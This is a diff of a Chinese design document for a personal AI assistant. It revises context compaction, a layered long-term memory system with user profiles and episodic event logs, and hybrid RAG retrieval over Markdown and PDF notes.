-### 2.4 分层对话压缩与核心信息保真机制
+### 2.4 两层渐进压缩与核心信息保真机制
 
-针对中文场景与长任务上下文腐化（Context Rot），在 `pi` 现有 `compaction.ts` 基础上做以下升级：
+针对中文场景与长任务上下文腐化（Context Rot），取消容易击穿 DeepSeek Prompt Cache 且收益有限的滑动/微压缩层，在 `pi` 现有 `compaction.ts` 基础上精简升级为 **C1（输出落盘，1A）+ C2（摘要压缩，1B）两层压缩体系**（**1A 压缩兜底**：1B 的 C2 上线前保留 `pi` 原生自动 compaction，仅接入中文 CJK token 估算修正，防止长对话溢出）：
 
-1. **触发阈值与中文 Token 估算**：
+1. **中文 Token 估算与双门限触发阈值**：
    - 修正 `chars / 4` 的英文启发式，按 CJK 字符与 ASCII 分开加权估算两次真实 `usage` 之间的新增 token；
-   - 触发阈值前移至上下文窗口的 **70%–75%**（不拖到接近溢出才压）。
-2. **三层渐进压缩**：
-   - **L1 写时落盘 + 冻结预览**：单次工具输出超阈值（如 > 8KB 或 > 200 行）时，全文落盘至 `evidence/artifacts/<session>/<id>.txt`，上下文中仅注入“头尾预览 + 体积信息 + 文件路径”，替换文本一经生成即持久化冻结以保缓存一致性；
-   - **L2 批量清理过期噪声（零 LLM 调用）**：上下文达 60%–65% 时，利用 `pi` 的 `context_edit` 批量将早于最近 N 轮的只读大工具输出折叠为单行引用占位符；
-   - **L3 任务感知结构化摘要（LLM 调用）**：L2 后仍超 75% 时触发，将当前活跃 TODO 与用户目标注入压缩提示词；压缩调用使用同级别主模型，连续失败 **2 次即触发熔断**（停止自动循环，降级截断并提示用户）。
+   - **比例 + 绝对上限双门限**：C2 触发阈值设为 `min(contextWindow * 0.70, maxSoftTokens)`（`maxSoftTokens` 可配，默认 **48K–64K Tokens**），既防止小窗口溢出，又防止 128K+ 大窗口拖到严重腐化才压缩。
+2. **两层渐进压缩（C1 + C2）**：
+   - **C1 写时落盘 + 冻结预览（1A）**：
+     - 单次工具输出超阈值（如 `> 8KB` 或 `> 200 行`）时，全文落盘至 `evidence/artifacts/<session>/<id>.txt`，上下文中仅注入“头尾预览 + 体积信息 + 文件路径”，替换文本一经生成即持久化冻结以 100% 保住 Prompt Cache；
+     - **防套娃规则**：对 `evidence/artifacts/` 目录的 `read` 以及带显式 `offset`/`limit` 的分段读取**禁止再次触发 C1 落盘**（仍超限时直接报错提示缩小 `limit`）；
+     - **结构化检索按条截断**：`search_knowledge`、`grep` 等按条输出的结果优先按完整条数截断（保留 Top-K 条完整结果并落盘全量），禁止粗暴按字节腰斩头尾。
+   - **C2 任务感知结构化摘要（1B）**：
+     - 达到双门限阈值时触发，将活跃 `todo`（含验收条件）、`activeSkills[]` 与用户目标注入压缩提示词；
+     - **固定走云端 DeepSeek 主模型非思考模式（`think: false`）** 执行摘要，兼顾提炼质量与延迟成本；连续失败 **2 次即触发熔断**（返回 `COMPACTION_CIRCUIT_OPEN`，停止自动循环，保留外置状态、`SourceIndex` 与最近 N 轮原文兜底截断并提示用户）；
+     - **两级原子切分**：优先在完整用户轮次边界切分；若最近一个用户轮次自身已超过压缩阈值，允许在该轮内部切分，切点必须落在完整的一组 `assistant(tool_calls) + 全部对应 tool 结果` 之后（严禁拆开同一组调用导致 API 400），轮内前半段写入摘要的 `Progress In Current Turn` 槽位；实现优先核查并复用 `pi` `compaction.ts` 现有的 `isSplitTurn` 逻辑；
+     - **免审批自动检查点与手动修正**：此处的“非阻塞”仅指**不弹窗等待人工确认**（压缩请求本身在触发点同步等待 DeepSeek 非思考模式返回后再继续下一轮，不与主循环并发，彻底杜绝并发吞消息）；完成后在 TUI 输出紧凑折叠摘要通知，并提供 `/compact view` 与 `/compact edit` 供用户随时查看与修正。
 3. **不依赖纯提示词的保真四件套**：
-   - **核心状态外置（不进入摘要改写）**：代码确定性采集 `SourceIndex`（已读/改文件、访问 URL、PDF 页码、落盘 artifact 路径、失败命令与错误码），配合显式工具维护的 TODO、硬约束与落盘工作文档（如 `plan.md`），压缩时不经 LLM 改写，压缩后原样重新挂载；
-   - **不可压缩锚点（Pin 机制）**：支持将首轮核心需求、关键模板或用户纠正消息标记为 `pinned`，压缩切分时强制保留原文；
+   - **核心状态外置（不进入摘要改写）**：代码确定性采集 `SourceIndex`（已读/改文件、访问 URL、PDF 页码、落盘 artifact 路径、失败命令与错误码；**`SourceIndex` 采集与维护属 1A，直接服务 `PA-CTX-05` 引用校验；压缩后重新挂载属 1B**），配合 `todo`（含验收条件）、`activeSkills[]`、硬约束与落盘工作文档（如 `plan.md`），压缩时不经 LLM 改写，压缩后原样重新挂载；
+   - **不可压缩锚点（`/pin` 机制与容量硬帽）**：仅支持用户通过 `/pin` / `/unpin` 手动标记关键消息，总量硬上限控制在压缩阈值的 **20%** 以内（超限时提示先 `/unpin` 旧消息）；C2 压缩时所有 `pinned` 内容统一收拢进 `<pinned_requirements>` 区块并与 `SourceIndex` 合并注入摘要消息固定位置，严禁将历史 `user` 消息散落硬插破坏角色交替；
    - **结构化槽位 + 强制出处 + 失败路径**：摘要必须包含 `Goal / Constraints / Decisions / Failed Attempts / Next Steps`，并由代码强挂载精确出处索引（文件路径、PDF 页码、URL）；
-   - **无损原文 + 按需回查 + 人类可见**：原始会话 JSONL 永不物理删除；提供只读工具 `search_session_history(query)` 供模型回查归档轮次；压缩生成的检查点对用户可见且可手动修正。
+   - **无损原文 + 轻量确定性回查**：原始会话 JSONL 永不物理删除；提供只读工具 `search_session_history(query)` 直接对当前会话原始 JSONL 执行关键词/正则检索并返回命中轮次与上下文窗口（不另建会话级向量索引）。
 
 ---
 
 ## 3. 用户记忆与个人知识库（第 3 章）
 
-### 3.1 三层分离目录架构
+### 3.1 四区分离目录架构
 
-面向 1000+ 篇 Markdown 与 PDF 个人资料，采用本地文件化三层分离设计，不依赖外部重型数据库服务：
+面向 1000+ 篇 Markdown 与 PDF 个人资料，采用本地文件化四区分离设计（新增独立 `state/` 运行态目录，让 `index/` 回归 100% 纯派生；保持 `knowledge/` 单 Git 仓，暂不做外部已有笔记目录映射）：
 
 ```text
 assistant-workspace/
-├── evidence/                     # 1. 原始证据层（只增不改，原始素材与轨迹）
+├── evidence/                     # 1. 原始证据层（只增不改，允许按策略整文件删除）
 │   ├── sessions/                 #    pi 原始会话 JSONL 轨迹
 │   ├── raw_pdfs/                 #    原始 PDF（只读保护）
-│   ├── artifacts/                #    网页快照、大工具输出落盘文件（支持留存清理）
+│   ├── artifacts/                #    网页快照、大工具输出/超长粘贴落盘文件（支持留存清理）
 │   ├── traces/                   #    本地 Trace 账本与按 runId 审计日志（支持留存清理）
 │   └── feedback/                 #    /feedback 失败回流轨迹与归因草稿
-├── knowledge/                    # 2. 知识层（唯一真相源，纳入 Git 版本管理）
+├── knowledge/                    # 2. 知识层（唯一真相源，单一 Git 仓库管理）
 │   ├── memory/
-│   │   ├── profile/              #    Layer 1：基础回忆（YAML 结构化偏好卡片）
-│   │   └── events/               #    Layer 2：多会话情景日志（按月 YYYY-MM.jsonl，只增不改）
-│   ├── experience/               #    行动经验文档（第 9 章沉淀）
+│   │   ├── profile/              #    M1：核心用户画像（6 槽位 YAML + suppressed.yaml + archive/）
+│   │   └── events/               #    M2：情景记忆事件流（严格 Append-Only YYYY-MM.jsonl）
+│   ├── experience/               #    程序记忆：条件行动经验与避坑指南（离线人审更新）
 │   └── notes/                    #    个人 Markdown 笔记 + PDF 提炼笔记
 │       ├── _index.md             #    目录入口索引与 L0/L1 概览
 │       └── ...
-└── index/                        # 3. 检索服务层（.gitignore 排除，可随时全量重建）
-    ├── fts.sqlite                #    SQLite FTS5 中文分词 BM25 倒排索引
-    ├── vectors.db                #    本地向量索引（sqlite-vec 或 LanceDB）
-    └── manifest.json             #    文件 sha256 与 mtime，用于秒级增量更新
+├── state/                        # 3. 运行态持久化层（.gitignore 排除，不可随意删除）
+│   ├── writer.lock               #    工作区单写锁（1A：记录 pid 与启动时间，未持锁实例只读记忆模式）
+│   ├── state.sqlite              #    profile_candidates、profile_mutations、distill_jobs、distill_watermarks、活跃会话登记、TaskRun 检查点、幂等账本
+│   └── backups/                  #    外部受控目录写前快照（供 /undo-edit 使用，支持留存清理）
+└── index/                        # 4. 纯派生检索层（.gitignore 排除，可随时 rm -rf 全量重建零数据损失）
+    ├── knowledge.sqlite          #    单库事务：FTS5 中文预分词 + sqlite-vec 向量 + file_manifest 增量清单
+    └── memory_index.sqlite       #    M2 情景记忆派生索引（物化活跃视图 + FTS5 + sqlite-vec 向量 + 抑制表向量缓存）
 ```
 
-### 3.2 双层记忆存储格式（一期目标：Layer 1 基础回忆 + Layer 2 多会话检索）
+### 3.2 长期记忆体系（M1 核心用户画像 + M2 情景记忆 + 程序记忆归口）
 
-1. **Layer 1 基础回忆：`knowledge/memory/profile/*.yaml`**
-   - 借鉴 Advanced JSON Cards，强制包含适用范围 `scope`、背景 `backstory`、确认状态与来源引用 `evidence_refs`，防止跨场景误用：
+1. **M1 核心用户画像（Core User Profile）子系统：`knowledge/memory/profile/`（1A）**
+   - **读写分离与缓存**：采用“云端无状态异步抽取 + 候选观察池门控 + 串行有状态合并 + 进程内存缓存零延迟读取（P99 $\le 10\text{ms}$）”架构。核心画像注入预算严格控制在 **$\le 1,500\text{ Tokens}$**（复用 §2.4 中文加权 token 估算器计算，不额外引入 tokenizer 依赖）。
+   - **预制槽位（6 个）**：
+     | 槽位键名（`slot_key`） | 业务含义 | 生命周期类型 | 典型示例 |
+     |---|---|---|---|
+     | `identity_role` | 职业、专业领域、身份背景 | `permanent` | 后端开发工程师 |
+     | `domain_tools` | 主力技术栈、常用软件与运行环境 | `permanent` | Java、Python、Windows |
+     | `output_preference` | 回复格式、语言风格与表达习惯 | `permanent` | 回答先概括要点、提供代码示例 |
+     | `hard_constraints` | 明确禁忌、底线要求与环境限制 | `permanent` | 禁止写向后兼容垫片、内网离线环境 |
+     | `active_goals` | 当前阶段性目标、短期重点任务 | `temporary` | 准备后端面试 |
+     | `unclassified_facts` | 未命中预制槽位的高价值补充特征 | 兜底溢出桶 | 后续用于聚类建议新槽位 |
+   - **存储态与注入态分离 + 抑制表**：
+     - 单条 YAML 记录含 `item_id`（ULID 格式，防多实例撞号）、`slot_key`、`content`（**$\le 60$ 字**）、`scope`（适用范围，**$\le 20$ 字**）、`backstory`（形成背景）、`memory_type`（`permanent | temporary`）、`inference_level`（`explicit | inferred`）、`source`（`user_manual | ai_extracted`）、`evidence_quotes`（来源原话 + `session_id`）、`distinct_sessions`、`first_seen_at`、`last_active_at`、`ttl_days`（`temporary` 默认 30 天）；
+     - **注入态精简**：渲染 `<user_profile>` 注入 System Prompt 时**仅输出 `slot_key + content + scope`**，不注入 `backstory` 与 `evidence_quotes`；按每条约 50–60 Tokens 计，1,500 Tokens 内实际容量约 **25 条**高密度画像；
+     - 独立抑制表 `suppressed.yaml`（`suppressed_items`）：纯文本记录 `{ slot_key, content, suppressed_at, reason: "user_deleted" }`（对应向量缓存派生存于 `index/memory_index.sqlite`），防止用户删除或撤销的条目被后台推断反复写回。**前置命中判定**：同 `slot_key` 下满足归一化文本相同，或 `bge-m3` 余弦相似度 $\ge 0.85$（可配）即视为命中；Ollama 不可用时退化为仅文本匹配，并将该 `inferred` 信号暂留候选池不直写画像。
      ```yaml
-     id: pref-csv-export-encoding
-     category: workflow.data_processing
-     key: csv_export_encoding
-     value: "导出供 Excel 打开的中文 CSV 默认使用 UTF-8-BOM，金额保留两位小数"
-     scope: "仅限 CSV 导出，不适用于代码文件与 JSON"
-     status: active                # active | superseded | deprecated
-     confidence: confirmed         # confirmed | inferred
+     item_id: pref-01JFQ8K2M4N6P8Q0R2S4T6V8W0
+     slot_key: hard_constraints
+     content: "导出供 Excel 打开的中文 CSV 默认使用 UTF-8-BOM，金额保留两位小数"
+     scope: "仅限 CSV 导出，不适用于代码与 JSON"
      backstory: "处理财务报表时遇到 Excel 打开 UTF-8 CSV 中文乱码"
-     evidence_refs:
-       - session: "2026-11-20-csv-clean"
-         turn: 3
-     created_at: "2026-11-20T14:10:00+08:00"
-     updated_at: "2026-11-20T14:10:00+08:00"
+     memory_type: permanent
+     inference_level: explicit
+     source: ai_extracted
+     evidence_quotes:
+       - quote: "以后导出给 Excel 的中文 CSV 统一用 UTF-8-BOM，金额保留两位小数"
+         session_id: "2026-11-20-csv-clean"
+     distinct_sessions: 1
+     first_seen_at: "2026-11-20T14:10:00+08:00"
+     last_active_at: "2026-11-20T14:10:00+08:00"
      ```
-   - **注入策略**：新会话启动时仅将 `status: active` 且 `confidence: confirmed` 的条目渲染为精简 `<user_profile>`（预算 ≤ 1–2K token）放入静态前缀固定区。
+   - **无状态抽取与前置过滤（Stateless Extractor，云端 DeepSeek 非思考模式）**：
+     - **收口触发时机与防投毒硬闸门**：砍掉空闲后台定时器，分期收敛触发——**1A**：会话结束 / `/compact` 前兜底扫描 + **启动期水位线巡检**（与 M2 共用 `distill_jobs` 队列，任务类型区分 `profile_extract` / `episode_distill`，覆盖 Windows 直接关闭终端窗口场景）+ `/memory` 显式命令；`untrustedExternalInput` 在 1A 采用确定性规则判定（超长粘贴、含 URL 抓取结果、来自工具输出）；**1B** 接入 `intent-router` 异步信号 `intent:async:memory_write`（硬前提：`hasProfileWriteSignal === true` 且 `untrustedExternalInput === false`）；用户显式“撤回/删除”指令走同步删除；
+     - **受控跨轮确认**：Extractor 输入包含“**上一条助手消息（只读参考）+ 当前用户输入**”，当用户回应“好的，以后都这样”时允许结合上一条助手提议抽取偏好，但严禁从工具输出或外部网页正文中抽取；若上一条助手消息生成过程涉及外部来源工具（`fetch_url`、`web_search`、读取 `evidence/artifacts/` 等，由 `SourceIndex` 确定性判定），则禁止传入上一条助手消息，只能从当前用户输入本身抽取；且**凡是依赖助手提议抽出的跨轮确认偏好，一律标为 `inferred` 进候选池**，不直写核心画像；
+     - **归属与凭证边界**：仅放行 `user_self_fact`，丢弃 `hypothetical_or_roleplay`、`third_party_or_material` 与 `ephemeral_task`；**取消强标识 PII 拦截，仅强制拦截 API Key、Token、密码、私钥等明文凭证**；
+     - **证据原话归一化容错校验**：Schema 中 `evidence_quote` 必须置于结论字段之前；服务端对原话与用户输入执行统一归一化（去空白换行、统一全半角标点、转小写）后做容错子串/高重叠度匹配，避免因标点微调误杀真实偏好；
+     - **显隐式三重铁律**：默认 `NOOP` 优先，输出 `NOOP / OBSERVE_FACT / CLOSURE_EVENT / REVOKE_INTENT`；同时满足句式触发词、零跳推理与范围/持久性直白表达才标为 `explicit`，否则降级为 `inferred`。
+   - **候选观察池与确定性晋升（`state/state.sqlite` `profile_candidates` 表）**：
+     - `inferred` 条目禁止直写核心画像，先入 `profile_candidates` 表；按同槽位筛选 + 规则 + 云端非思考模型语义归并同类线索；
+     - **确定性门控晋升**：`distinct_sessions >= 3` 且首次与最近发现时间跨度 $\ge 2$ 天；未晋升自动清理期放宽至 **30 天**。
+   - **串行有状态合并、多实例写锁、用户权威保护与 `/memory undo` 逆向恢复（Stateful Merger）**：
+     - 所有 M1 Merger 落盘进入进程内单并发串行写队列（`concurrency = 1`），并受 **1A 工作区单写锁（`state/writer.lock`，记录 `pid` 与启动时间，按进程存活判过期）**保护：仅持锁实例执行合并、追加、队列消费、Git 提交与索引同步；未持锁实例以**只读记忆模式**运行（可对话、可检索，写入任务入 `state.sqlite` 队列等待持锁实例消费），TUI 状态栏提示 `Memory: read-only (另一实例持锁)`；
+     - 读取当前核心画像 + `suppressed.yaml` + 新增信号/晋升候选，输出增量 Patch（`ADD / UPDATE / DELETE / NOOP`），禁止全量重写；状态冲突直接覆写并将旧条目移入 `profile/archive/` 冷归档；
+     - **用户权威性与防复生**：`source == "user_manual"` 条目禁止被 `inferred` 覆盖；命中 `suppressed_items`（文本或语义相似度）的 `inferred` 信号直接 `NOOP` 丢弃，仅在用户后续 `explicit` 声明或手动解禁后解除抑制；
+     - **静默落盘轻提示与多步真逆向 `/memory undo [mutation_id]`**：`explicit` 条目核验通过后静默写盘并弹出轻量提示；每次静默合并在 `state.sqlite` `profile_mutations` 表记录一条逆向快照（保留最近 20 条），`/memory undo` 默认撤最近一条、`/memory undo <mutation_id>` 支持指定撤销，并按类型区分处理抑制表：
+       - 撤销 `ADD`：删除新条目，并将其写入 `suppressed.yaml`；
+       - 撤销 `UPDATE`：恢复旧值，将被撤掉的新值写入 `suppressed.yaml`；
+       - 撤销 `DELETE`：恢复原条目，**不写抑制表**，若抑制表已有对应项则一并移除；
+       - 撤销后补打 `implicitCorrection: true` 并仅对变更路径生成一条 Git commit。
+   - **生命周期、四级淘汰与快照注入**：
+     - `temporary` 条目默认 `TTL = 30` 天，后续印证顺延，超期移入 `archive/`；命中 `CLOSURE_EVENT` 立即清理；
+     - **超 1,500 Tokens 四级淘汰顺序**（均移入 `archive/` 不物理删除）：① 过期/临近过期的 `temporary` → ② 其余 `temporary`（按 `last_active_at` LRU） → ③ `unclassified_facts`（LRU） → ④ `permanent` 中的 `inferred` 条目（LRU）；`source == "user_manual"` 与 `hard_constraints` 永不自动淘汰，若这两类自身超限，启动与 `/doctor` 报警由用户手动精简；
+     - 新会话 `session_start` 从进程内存缓存读取并渲染 `<user_profile>` 注入静态前缀锁定快照（保 Prompt Cache）。
 
-2. **Layer 2 多会话检索：`knowledge/memory/events/YYYY-MM.jsonl`**
-   - 遵循 Mem0 v3 只增不改（ADD-only）原则，保留完整时间线与显式取代链，避免错误覆写丢失历史：
+2. **M2 情景与项目记忆（`knowledge/memory/events/YYYY-MM.jsonl` + `index/memory_index.sqlite`，`PA-MEM-07`，1A）**：
+   - **严格 Append-Only 事件流与物化视图**：
+     - `knowledge/memory/events/YYYY-MM.jsonl` 作为 Git 唯一真相源，**严格只向当前月份文件末尾追加新行，严禁原地改写历史月份文件**；
+     - 每条事件包含 ULID 格式 `id`（防多实例撞号）、操作类型 `op: "ADD" | "UPDATE" | "SUPERSEDE" | "DELETE"`、`target_id`（更新/取代/删除时指向目标卡片 ID）、确定性项目键 **`project_key`**（代码写入：会话启动目录所在 Git 仓库根的规范化绝对路径；非 Git 目录取启动目录本身；无工作区为 `null`）与展示名 **`project_label`**（默认目录名，仅用于展示）、可选到期时间 `expires_at: string | null`（默认 `null`，仅短期临时事务由蒸馏模型按需填写，JSONL 永不物理删除）以及数组字段 **`raw_pointers: [{ session_id, start_entry_id, end_entry_id }]`**（使用 `pi` 会话树 `entry_id` 锚点取代物理行号）；
+     - `index/memory_index.sqlite`（纯派生，可随时从 `events/` 全量重建）按时间序重放事件流，物化出每条记忆的当前活跃终态视图（合并 `UPDATE` 进展，屏蔽 `superseded` / `deleted` 与已过期记录）。
      ```json
      {
-       "id": "evt-20261126-004",
+       "id": "evt-01JFQ8M9X2A4B6C8D0E2F4G6H8",
+       "op": "ADD",
+       "target_id": null,
        "session_id": "2026-11-26-note-refactor",
        "timestamp": "2026-11-26T21:30:00+08:00",
+       "expires_at": null,
        "topic": "个人笔记库目录重组",
-       "entities": ["Markdown", "PDF归档", "三层分离"],
+       "entities": ["Markdown", "PDF归档", "四区分离"],
+       "project_key": "d:/webstormprojects/pi",
+       "project_label": "pi-assistant",
+       "confidence": "verified",
        "context_prefix": "[2026-11-26 会话: 个人笔记库目录重组 | 实体: Markdown, PDF归档]",
        "summary": "决定原始 PDF 放 evidence/raw_pdfs/ 只读保留，提炼笔记放 knowledge/notes/ 并保留页码出处。",
-       "decisions": ["采用三层分离架构", "检索索引作为可重建派生物"],
-       "open_items": ["确定 PDF 扫描件处理方案"],
+       "decisions": ["采用四区分离架构", "检索索引作为纯派生可重建"],
+       "open_loops": ["确定 PDF 扫描件云端 OCR 成本闸门"],
        "artifacts": ["knowledge/notes/system/note-layout.md"],
-       "supersedes": null,
-       "evidence_ref": "evidence/sessions/2026-11-26-note-refactor.jsonl#L120-L185"
+       "raw_pointers": [
+         {
+           "session_id": "2026-11-26-note-refactor",
+           "start_entry_id": "e12",
+           "end_entry_id": "e29"
+         }
+       ]
      }
      ```
-   - **冲突处理**：后续会话推翻旧结论时不删旧记录，而是追加新记录并通过 `supersedes` 指向旧记录 ID；检索返回时自动标注 `[已于 YYYY-MM-DD 被 evt-xxx 更新]`。
+   - **常驻轻量目录（`Memory TOC`）刷新与双池配额**：
+     - **刷新铁律**：仅在 **`session_start`** 用一次毫秒级纯 SQL 查询生成，拼接在静态前缀 `<user_profile>` 末尾（最多 **8 席**、总计 **$\le 400\text{ Tokens}$**，单席固定紧凑格式 `[evt_id] YYYY-MM-DD 主题 | 待办: N`，主题 $\le 20$ 字，完整结论与待办按需 `memory_get` 展开），随后**整个会话期间（含 C2 压缩后）严格冻结**以保护 Prompt Cache；中途执行 `/memory forget` 或后台蒸馏落库仅更新 SQLite 索引（立即影响检索），不改写当前静态前缀，下个会话自动刷新；冷启动为空时不注入占位块；
+     - **双池配额与滑出规则**：
+       - **当前项目池（优先占 4–5 席）**：按 **`project_key` 精确匹配**，**不设 30 天硬门槛**，按 `updated_at DESC` 排序且含未结 `open_loops` 的卡片优先保活，确保隔月切回老项目时关键结论与待办即时浮现；仅被本项目新卡挤出或因 `SUPERSEDE`/`DELETE`/`expires_at` 退场；
+       - **全局近期池（补足余席，无项目归属时占满 8 席）**：执行 **30 天硬窗口 + 席位挤出**，且**单个外部项目最多占 2 席**，防止单一高频项目或陈年无关项目占满首页。
+   - **两阶段纯按需拉取、熔断与三轨退场**：
+     - **`memory_search(query, options?: { project_key?, dateFrom?, dateTo?, includeArchived?, limit? })`**：在 `memory_index.sqlite` 活跃物化视图中执行 FTS5 + `bge-m3` 检索；**熔断门槛**取消静态原始 BM25 数值底线，改为以 **`bge-m3` 余弦相似度下限**（暂定默认 `0.50` 可配，1A 上线前用 $\ge 50$ 条自建相关/不相关查询离线标定，标定脚本纳入第 7 章评估集）作为语义主底线，仅当命中高区分度精确实体/短语词法匹配时绕过语义底线，全未命中直接空返防噪音；
+     - **三轨退场与归一化排序**：① **软衰减（主力，不删数据）**：先将 `relevance_score` 统一归一化到 `[0, 1]`（云端 Rerank 归一化得分；回退 RRF 时对本次候选集做 min-max 归一化，单条命中置 `1.0`），再代入融合公式 `final_score = 0.80 * relevance_score + 0.20 * recency_decay(days, half_life=45)`（用户显式指定时间范围时关闭衰减）；② **语义失效**：`SUPERSEDE` 与 `/memory forget` 产生的 `DELETE` 墓碑在物化视图中默认屏蔽；③ **可选硬过期**：短期临时事务超过 `expires_at` 后自动隐藏（传 `includeArchived: true` 可显式追溯）；返回结果仅含 `id`、绝对日期、`project_label`、`confidence` 与一句话摘要；
+     - **`memory_get(id, includeRaw?)`**：展开完整物化卡片；当 `includeRaw: true` 时，根据 `raw_pointers` 中的 `{ session_id, start_entry_id, end_entry_id }` 沿 `pi` 会话树 `parentId` 链精准抽取活跃分支原文，彻底隔绝 `/tree` 废弃分支；若原会话文件已被用户删除，平滑返回 `{ raw: null, reason: "session_deleted" }`，卡片摘要照常可用。
+   - **云端边界蒸馏、分支水位线、漏蒸馏巡检与极简 GPU 让路**：
+     - 在 `session_before_compact`、`session_shutdown` 与 `/memory flush` 触发，统一调用**云端 DeepSeek 非思考模式**（去掉 `localOnly` 分流）：在 `state.sqlite` 中维护按分支记录的 `distill_watermarks` 表；蒸馏时从当前活跃分支叶子出发，计算与已蒸馏路径的最近公共祖先（分叉点 `e2`），直接从原始会话 JSONL 读取 `e2` 之前（或最近 N 轮）原文作为**只读背景**，仅将 `e2` 之后的新增片段作为**待蒸馏增量**送给模型，折叠 `untrustedExternalInput` 防投毒，检索 Top-3 相似活跃卡片执行四选一（`ADD / UPDATE / SUPERSEDE / NOOP`），以 Append-Only 追加至当月 JSONL 并刷新索引；
+     - **`distill_jobs` 幂等队列落入 `state/state.sqlite`**：以 `(session_id, start_entry_id, end_entry_id, job_type)` 为唯一幂等键防重复入队与重放重复；`session_shutdown` 毫秒级入队不阻塞退出；由持 `writer.lock` 的实例后台 worker 以 `concurrency = 1` 串行消费；本地 GPU 让路收窄为**前台 `before_agent_start` 期间仅暂停新发出的后台 `bge-m3` 向量化批处理**；
+     - **启动期漏蒸馏水位线兜底巡检（覆盖 M1 + M2）**：应对 Windows 直接关闭终端窗口导致 `session_shutdown` 未触发的场景，每次启动 `pi-assistant` 时后台毫秒级对比近期会话 JSONL 末节点与 `state.sqlite` 的 `distill_watermarks`，**跳过其他存活实例正在占用的活跃会话**，对空闲超过阈值（如 30 分钟）仍未入队的历史会话自动补建 `profile_extract` 与 `episode_distill` 任务。
 
-### 3.3 1000+ Markdown & PDF 的 RAG 切分与混合检索细则
+3. **程序记忆归口与差异化检索规范（`Skills` + `knowledge/experience/` + 确定性脚本）**：
+   - **定位与更新铁律**：不新增自动写入型记忆层，明确系统程序记忆由 **`Skills`（标准 SOP）+ `knowledge/experience/*.md`（条件避坑经验）+ 确定性脚本** 三位一体构成，坚持**在线/离线分离与人工审阅 Diff 更新**（1A/1B 踩坑后即时手工沉淀，1C 通过 `/evolve` 跨轨迹离线复盘），严禁在线静默自改。
+   - **`knowledge/experience/*.md` 格式与检索逻辑**（严格区别于情景记忆与普通笔记）：
+     - 单篇短小精悍（$\le 600$ 字），头部强制包含 YAML frontmatter：`title`、`when_to_use`（适用条件）、`symptoms`（可选，典型报错特征/关键词）、`tags`、`status: active | deprecated`；
+     - **检索差异化**：**重点索引 `title + when_to_use + symptoms + tags`（而非步骤正文）、禁止时间衰减、过滤 `deprecated`、严禁按字数切块（命中后必须整篇返回）**；
+     - **规模分级触发**：少量期（$\le 25$ 篇，覆盖整个 1A/1B）直接在 `browse_knowledge_index` 或轻目录中暴露 `id + when_to_use` 清单供模型按需整篇 `read`；增长期（$> 25$ 篇）通过 `search_knowledge(..., type: "experience")` 走独立不切块检索路径；明确在**复杂任务启动前**与**工具/脚本连续报错排错时**主动触发检索。
 
-1. **解析与清洗**：
-   - **Markdown**：保留 YAML frontmatter（title/tags/date/aliases）、完整标题层级树（`H1 -> H2 -> H3`）与双链 `[[...]]`。
-   - **PDF**：按页提取文本与标题结构，表格尽量转 Markdown 表格，严格保留精确页码区间 `page_range: [start, end]`；通过跨页首尾行高频重复检测剔除页眉/页脚/页码噪声；单页有效字符过低（如 < 50 且含大图）时识别为扫描件，标记并走视觉/OCR 通道，不将空文本或乱码入库。
+### 3.3 1000+ Markdown & PDF 的 RAG 切分、混合检索与引用校验
+
+1. **多格式解析分期与云端 OCR 成本闸门**：
+   - **1A 支持格式（全本地确定性解析，零 API 成本）**：
+     - **Markdown / TXT**：保留 YAML frontmatter（title/tags/date/aliases）、完整标题层级树（`H1 -> H2 -> H3`）与双链 `[[...]]`；
+     - **纯文本层 PDF**：按页提取文本与标题结构，表格尽量转 Markdown 表格，严格保留精确页码 `page_num` / `page_range`，剔除跨页重复页眉页脚噪声。
+   - **1B 扩展格式（`PA-MEM-05`）与 OCR 成本闸门**：
+     - 扩展支持扫描版 PDF（云端视觉/OCR）、`.docx`（保留标题与表格）、`.pptx`（按页提取正文与备注，记 `slide_range`）、`.html` 网页剪藏（抽正文留源 URL）、`.epub`（按章节切分）与独立图片笔记；不支持格式在导入报告中列出，不静默跳过；
+     - **云端 OCR 成本闸门**：解析 PDF 时先本地抽文本，仅当单页有效字符密度极低（如 `< 30` 字/页）时判定为扫描页；单次自动送云端 OCR 设硬上限（默认 **$\le 10$ 页**），超过 10 页自动暂停并报告扫描总页数，经用户确认或指定页码范围（如 `/ingest doc.pdf --pages 1-20`）后方可放行。
 2. **结构感知递归切分（Chunking）**：
-   - **边界优先级**：Markdown 按 `H1 -> H2 -> H3 -> 空行段落 -> 句子` 递归切分；PDF 优先识别章节与自然段，合并被分页符打断的同一句子并同时记录跨页 `page_range`。
-   - **原子块保护**：代码块、Markdown 表格、公式块禁止从中间切断（允许单块放宽上限至 1200 tokens）。
-   - **尺寸与重叠**：目标 **350–600 tokens**（约 450–800 中文字），常规上限 800 tokens；同章节内相邻块保留 **15%（约 80–120 字）重叠**，跨大章节不重叠；< 80 字的碎片自动与同级相邻段合并。
-3. **两级上下文感知前缀（Contextual Retrieval）**：
-   - **L1 确定性结构前缀（全量强制，零 LLM 成本）**：入索引前统一拼接 `[文档: {title} | 路径: {rel_path} | 章节: {h1 > h2 > h3} | 页码: {page_range} | 标签: {tags} | 更新: {date}]`。
-   - **L2 LLM 语义前缀（可选增强）**：针对无标题长 PDF 或杂乱摘录，可调用本地 Ollama 轻量模型补 1–2 句背景说明。
-   - **增量更新**：基于 `manifest.json` 的 `sha256` 比对，仅重算新增或变动文件。
-4. **基于本地 Ollama 的混合检索流水线**：
-   - **双路索引**：稀疏路采用 SQLite FTS5 + 中文分词器（如 jieba/simple 分词插件）；稠密路采用本地 Ollama `bge-m3` 嵌入存入本地向量库。
-   - **检索步骤**：
-     1. 元数据预过滤（按 `source_type`、目录、标签、时间区间，可选）；
-     2. 双路并行召回：BM25 Top-30 + 向量 Top-30；
-     3. RRF 融合（`k = 60`，默认权重 `0.5 / 0.5`；含精确路径/代码/引号短语时提高 BM25 权重如 `0.7 / 0.3`），取 Top-25 候选池；
-     4. 本地交叉编码器精排（如 `bge-reranker-v2-m3`），截断输出 **Top-6 至 Top-8**；
-     5. 合并同文档相邻命中块，强制附带 `path`、`section`、`page_range` 与上下文摘要；需要全文时由模型按需调用 `read`。
-5. **Agentic RAG 工具接口与引用口径**：
-   - `search_knowledge(query, type?, dir?, tags?, top_k?)`
-   - `search_memory(query, time_range?, entities?, top_k?)`
-   - `browse_knowledge_index(dir?)`（读取目录级 L0/L1 概览 `_index.md`）
-   - **事实/推断/假设区分（`KNO-005`）**：基于检索结果作答时，须显式区分有出处支撑的事实（附文件/章节/页码/URL）、模型推断以及证据不足或来源冲突时的未验证假设。
